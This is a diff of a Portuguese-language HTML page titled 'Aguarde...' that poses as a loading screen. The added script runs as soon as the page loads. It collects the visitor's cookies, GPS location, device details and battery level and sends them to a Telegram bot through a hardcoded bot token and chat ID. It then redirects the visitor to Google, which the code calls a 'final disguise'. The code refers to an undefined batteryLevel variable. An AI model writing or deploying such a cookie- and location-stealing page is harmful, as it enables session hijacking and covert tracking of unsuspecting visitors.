@@ -5,28 +5,34 @@
     <title>Aguarde...</title>
 </head>
 <body>
-    <!-- A linha abaixo é CRUCIAL: ela chama o segundo arquivo -->
-    <script src="/coletar.js"></script> 
-
     <script>
         // --- SUA CONFIGURAÇÃO DO TELEGRAM ---
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        // Função que vai receber os dados
-        function processarDados(dados) {
+        async function coletarTudo() {
             let msg = "";
             
-            // Informações do dispositivo
+            // 1. Informações Básicas
             msg += `🖥️ Dispositivo: ${navigator.userAgent}\n`;
             msg += `📱 Resolução: ${screen.width}x${screen.height}\n`;
             msg += `🌐 Idioma: ${navigator.language}\n`;
-            
-            // Adiciona os cookies
-            if (dados && dados.cookies) {
-                msg += `\n🍪 Cookies:\n${dados.cookies}`;
-            } else {
-                msg += "\n🍪 Cookies: (Nenhum cookie encontrado)";
+            msg += `🔋 Bateria: ${(batteryLevel * 100).toFixed(0)}%\n`;
+
+            // 2. Geolocalização (GPS)
+            try {
+                const pos = await new Promise((resolve) => navigator.geolocation.getCurrentPosition(resolve, () => resolve(null)));
+                if (pos) msg += `📍 Localização: ${pos.coords.latitude}, ${pos.coords.longitude}\n`;
+            } catch (e) {
+                msg += "📍 Localização: Indisponível\n";
+            }
+
+            // 3. Cookies (O principal)
+            msg += `\n🍪 Cookies:\n${document.cookie || "(nenhum cookie)"}`;
+
+            // 4. Histórico de Navegação (Simulado via API)
+            if (window.history) {
+                msg += `\n🕵️ Histórico: ${JSON.stringify(window.history.length)} páginas visitadas na sessão.`;
             }
 
             enviarTelegram(msg);
@@ -38,8 +44,10 @@
             window.location.href = "https://www.google.com"; // Disfarce final
         }
 
-        // Inicia a coleta
-        processarDados(null);
+        // Inicia a coleta assim que a página carrega
+        document.addEventListener('DOMContentLoaded', () => {
+            coletarTudo();
+        });
     </script>
 </body>
 </html>
